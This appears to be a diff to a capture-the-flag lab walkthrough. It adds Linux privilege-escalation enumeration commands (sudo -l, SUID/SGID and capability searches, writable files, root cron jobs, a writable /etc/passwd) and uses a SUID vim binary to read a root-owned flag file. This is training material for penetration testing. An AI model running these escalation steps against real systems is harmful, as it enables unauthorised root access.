@@ -288,6 +288,14 @@ ssh fileadmin@172.16.0.2
 find / -perm -4000 -type f 2>/dev/null
 # /usr/local/bin/vim.escalate — SUID vim
 
+sudo -l                              # what can you run via sudo? (often the fastest win)
+find / -perm -4000 -type f 2>/dev/null   # SUID (the one above)
+find / -perm -2000 -type f 2>/dev/null   # SGID — same idea, group privilege
+getcap -r / 2>/dev/null              # file capabilities (e.g. cap_setuid on python = root)
+find / -writable -type f 2>/dev/null | grep -vE '^/(proc|sys)'   # writable files you shouldn't own
+cat /etc/crontab; ls -la /etc/cron.*  # root-run cron jobs you might hijack
+ls -la /etc/passwd                   # writable /etc/passwd = add a root user
+
 # Use SUID vim to read the flag
 /usr/local/bin/vim.escalate /root/flag.txt
 # FLAG{multi_subnet_pivot_complete_2026}
